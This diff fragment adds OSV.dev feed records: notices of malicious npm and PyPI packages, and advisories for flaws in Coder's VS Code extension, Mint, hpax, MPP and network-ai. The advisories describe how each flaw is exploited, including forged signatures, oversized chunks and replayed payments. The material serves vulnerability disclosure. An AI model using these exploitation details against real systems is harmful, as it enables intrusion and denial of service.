+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21915",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21915",
+    "ecosystem": "npm",
+    "packages": [
+      "@umage.ai/decks-viewer-win32-x64"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [
+      "GHSA-3q5j-w2p2-v822"
+    ],
+    "title": "Malicious code in @umage.ai/decks-viewer-win32-x64 (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: ghsa-malware (427a7c731ce1fcdba1714919ca7543c19d1d76389edddcf736d4865650c9afe5) Any computer that has this package installed or running should be considered fully compromised. All secrets and keys stored on that computer should be rotated immediately from a different computer. The package should be removed, but as full control of the computer may have been given to an outside entity, there is no guarantee that removing the package will remove all malicious software resulting from installing it.",
+    "published": "2026-12-15T22:36:20Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21915",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21914",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21914",
+    "ecosystem": "npm",
+    "packages": [
+      "@dead.internet.company/llm-redteam-fuzzer"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [
+      "GHSA-v2jh-p2cm-8vm9"
+    ],
+    "title": "Malicious code in @dead.internet.company/llm-redteam-fuzzer (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: ghsa-malware (933ff7df1436e85787228f27a11fced7a429b6cd24ee6df88dfd3bbf9c085312) Any computer that has this package installed or running should be considered fully compromised. All secrets and keys stored on that computer should be rotated immediately from a different computer. The package should be removed, but as full control of the computer may have been given to an outside entity, there is no guarantee that removing the package will remove all malicious software resulting from installing it.",
+    "published": "2026-12-15T20:31:04Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21914",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:GHSA-9q2g-22gh-hmgg",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "GHSA-9q2g-22gh-hmgg",
+    "ecosystem": "npm",
+    "packages": [
+      "coder.coder-remote"
+    ],
+    "malicious": false,
+    "severity": "HIGH",
+    "aliases": [
+      "CVE-2026-69154"
+    ],
+    "title": "Coder VS Code extension allowed workspace settings to trigger command execution",
+    "description": "### Impact The Coder extension for VS Code allowed workspace and folder settings to override security-sensitive Coder settings. A malicious repository could include a `.vscode/settings.json` file that changed settings such as `coder.headerCommand` or `coder.tlsCertRefreshCommand`, which the extension later executed as shell commands. Other affected settings could redirect the Coder CLI binary or download source, inject CLI or SSH flags, replace TLS material, disable TLS verification, or change identity and credential-storage behavior. An attacker needs to convince a victim with the Coder extension installed to open a malicious workspace or repository. When the extension activates and reads the affected settings, attacker-controlled commands may execute with the victim user's privileges. The issue also applied to untrusted workspaces because the extension declared untrusted workspace support without preventing these workspace-controlled settings from being consumed. ### Affected versions Coder VS Code extension versions greater than or equal to 0.1.20 and earlier than 1.14.6 are affected. ### Patches The issue is fixed in version [1.14.6](https://github.com/coder/vscode-coder/releases/tag/v1.14.6). The fix marks security-sensitive settings as `machine` or `application` scoped in the VS Code extension manifest, so VS Code ignores workspace and folder values for those settings before they reach the extension. ### Workarounds Upgrade to version 1.14.6 or later. If upgrading immed",
+    "published": "2026-12-15T21:12:36Z",
+    "url": "https://osv.dev/vulnerability/GHSA-9q2g-22gh-hmgg",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:GHSA-c59h-fq4p-r36r",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "GHSA-c59h-fq4p-r36r",
+    "ecosystem": "Hex",
+    "packages": [
+      "mint"
+    ],
+    "malicious": false,
+    "severity": "HIGH",
+    "aliases": [
+      "CVE-2026-56810",
+      "EEF-CVE-2026-56810"
+    ],
+    "title": "Mint HTTP/1 chunked response decoder allows unbounded memory consumption",
+    "description": "### Summary Mint (`Mint.HTTP1`) contains an unbounded-memory denial of service in its chunked transfer-encoding decoder. When decoding a `chunked` response body, Mint buffers every partial fragment of the current chunk in memory and does not release it to the caller until the full declared chunk length has arrived. The chunk size is read straight from the server and parsed with no upper bound, so a malicious or compromised server can announce one enormous chunk and then dribble bytes without ever completing it, forcing the client to accumulate the whole (never-finished) chunk in memory. Any unauthenticated remote server that a Mint client can be steered to reach (via a redirect, SSRF, or webhook fetch) can trigger it. ### Details The bug lives in `Mint.HTTP1`'s chunked-body decoder in `lib/mint/http1.ex`, primarily `decode_body/5` and its helper `add_body_to_buffer/2`. **1. Unbounded chunk-size parsing.** The chunk size line is parsed with `Integer.parse(data, 16)` with no maximum. A server can declare a chunk of arbitrary size, e.g. a size line of `7FFFFFFF` (~2 GiB). **2. Buffer-until-complete decoding.** For a chunk of declared `size`, the decoder computes `new_size = size - byte_size(data)` and, while the chunk is not yet complete (`new_size > 0`), appends every received fragment to `request.data_buffer` via `add_body_to_buffer/2` (an unbounded iolist). Data is only emitted to the caller once the full declared length has been received, when `add_body/3` collapses and flus",
+    "published": "2026-12-15T19:43:57Z",
+    "url": "https://osv.dev/vulnerability/GHSA-c59h-fq4p-r36r",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21913",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21913",
+    "ecosystem": "npm",
+    "packages": [
+      "@onecrew/lite-win32-x64"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [
+      "GHSA-9hq7-pf57-p2mq"
+    ],
+    "title": "Malicious code in @onecrew/lite-win32-x64 (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: ghsa-malware (88f0b247d41430db7082cdc49cd90dbe7d2afc51c60416d233a8f48b316b0a56) Any computer that has this package installed or running should be considered fully compromised. All secrets and keys stored on that computer should be rotated immediately from a different computer. The package should be removed, but as full control of the computer may have been given to an outside entity, there is no guarantee that removing the package will remove all malicious software resulting from installing it.",
+    "published": "2026-12-15T18:23:13Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21913",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21912",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21912",
+    "ecosystem": "PyPI",
+    "packages": [
+      "tickmetric"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in tickmetric (PyPI)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: kam193 (9bfd8fd200ea3bc3e8a8468112ab809dd9ee6dc0c5775b49c6a49b5b6a0be042) Installing the package or importing the module exfiltrates basic information about the host, and the package has no other purpose. --- Category: PROBABLY_PENTEST - Packages looking like typical pentest packages, but also anything that looks like testing, exploring pre-prepared kits, research & co, with clearly low-harm possibilities. Campaign: GENERIC-standard-pypi-install-pentest Reasons (based on the campaign): - The package contains code to exfiltrate basic data from the system, like IP or username. It has a limited risk. - The package overrides the install command in setup.py to execute malicious code during installation.",
+    "published": "2026-12-15T16:59:05Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21912",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:GHSA-vp5h-xh25-44wf",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "GHSA-vp5h-xh25-44wf",
+    "ecosystem": "Hex",
+    "packages": [
+      "mpp"
+    ],
+    "malicious": false,
+    "severity": "HIGH",
+    "aliases": [
+      "CVE-2026-67581",
+      "EEF-CVE-2026-67581"
+    ],
+    "title": "MPP EVM payment proofs can be replayed across challenges",
+    "description": "## Impact `MPP.Methods.EVM.verify/2` (up to and including v0.6.2) verified an already-broadcast on-chain payment by fetching the transaction receipt and matching a transfer purely on `token`/`to`/`amount` (ERC-20) or `to`/`value` (native). It performed **no single-use binding** of the transaction-hash proof to a challenge or to prior use. The generic `MPP.Plug` dedup store keys on `challenge.id`, which is freshly generated per 402 response, so it did **not** prevent reuse of the same settled transaction hash. On a static-price route, one historical transfer matching the charge's `token`/`to`/`amount` could therefore satisfy an unbounded number of future charges (payment-proof replay). Unlike the Tempo method — which enforces single-use via an attribution-memo binding plus an optional tx-hash dedup store — the EVM method had neither guard. ## Patch The EVM method now supports an optional `\"store\"` config (a module implementing `MPP.Tempo.Store`, or `{MPP.Tempo.ConCacheStore, opts}`) that makes each on-chain transaction hash single-use: the canonical (lowercased) hash is checked before verification and atomically committed (`check_and_mark/2`, with a non-atomic `put/2` fallback) after successful verification — keyed on the tx hash, not the per-402 challenge id. Store misconfiguration is rejected at init via `validate_config!`. ## Residual limitation With a store configured each transaction is single-use, but the hash-pointer credential carries no on-chain binding to a specific ",
+    "published": "2026-12-15T16:57:31Z",
+    "url": "https://osv.dev/vulnerability/GHSA-vp5h-xh25-44wf",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:GHSA-3jf7-33vc-hgf4",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "GHSA-3jf7-33vc-hgf4",
+    "ecosystem": "npm",
+    "packages": [
+      "network-ai"
+    ],
+    "malicious": false,
+    "severity": "HIGH",
+    "aliases": [
+      "CVE-2026-64623"
+    ],
+    "title": "network-ai: APSAdapter fail-open signature verification enables privilege escalation",
+    "description": "### Summary `APSAdapter` in `network-ai` initialises with a `verificationMode` of `'local'` by default. When no custom `verifySignature` callback is provided, the built-in fallback verifier at `adapters/aps-adapter.ts:267–269` treats **any non-empty string** as a valid cryptographic signature. An unauthenticated network attacker can submit a forged APS delegation payload carrying an arbitrary `scope` (e.g. `shell:exec`) and a single-character `signature`, bypass signature verification entirely, and obtain a signed `SHELL_EXEC` permission-grant token from `AuthGuardian`. This constitutes a complete privilege-escalation path with no authentication requirement at the adapter layer. ### Details `APSAdapter.verifyDelegation()` contains the following default implementation: ```ts // adapters/aps-adapter.ts:267-269 // Default: non-empty signature + valid depth = trusted // In production, replace with actual crypto verification return delegation.signature.length > 0; ``` The vulnerability arises from a fail-open default: if a caller initialises `APSAdapter` without supplying a `verifySignature` callback, the library never performs any real cryptographic check. The full exploit chain is as follows: 1. **`adapters/adapter-registry.ts:437`** — The public `executeAgent(agentId, payload, context)` entry point accepts caller-controlled payload with no authentication guard at the adapter layer. 2. **`adapters/adapter-registry.ts:525`** — The registry dispatches the payload verbatim to the r",
+    "published": "2026-12-15T16:30:33Z",
+    "url": "https://osv.dev/vulnerability/GHSA-3jf7-33vc-hgf4",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:GHSA-jj2p-32j7-whj2",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "GHSA-jj2p-32j7-whj2",
+    "ecosystem": "Hex",
+    "packages": [
+      "hpax"
+    ],
+    "malicious": false,
+    "severity": "HIGH",
+    "aliases": [
+      "CVE-2026-58226",
+      "EEF-CVE-2026-58226"
+    ],
+    "title": "hpax: Unbounded HPACK integer decoding can cause CPU denial of service",
+    "description": "### Summary `hpax`, the Elixir HPACK (HTTP/2 header compression) decoder used by the Mint/Bandit ecosystem, decodes HPACK variable-length integers with no cap on the decoded value or the number of continuation octets. An unauthenticated remote attacker who can send an HTTP/2 header block to any server using this decoder can supply a single integer built from a long run of continuation octets, forcing the decoder into superlinear (≈O(N²)) bignum arithmetic. Each small, cheaply-crafted request costs the server a large, attacker-controlled amount of CPU (a denial-of-service amplification). ### Details HPACK encodes an integer that does not fit in its prefix by continuing it across following octets: each octet with the high bit set contributes 7 more value bits and signals \"more to come\", and the first octet with the high bit clear terminates the integer. The bug is in `decode_remaining_integer/3` in `lib/hpax/types.ex`, reached from the integer entry point `decode_integer/2` and ultimately from the public `HPAX.decode/2` in `lib/hpax.ex`. The routine accumulates the running value as `int + (value <<< m)`, where the shift amount `m` grows by 7 for every continuation octet consumed. The only stopping conditions are the terminating octet and a fallback clause that returns `:error` on truncated/empty input. Nothing halts decoding because the integer grew too large or because too many octets were consumed: there is no value cap and no octet-count cap. Because BEAM integers are arbitr",
+    "published": "2026-12-15T16:22:06Z",
+    "url": "https://osv.dev/vulnerability/GHSA-jj2p-32j7-whj2",
+    "fetched": "2026-12-16T06:08:09Z"
+  }
+]
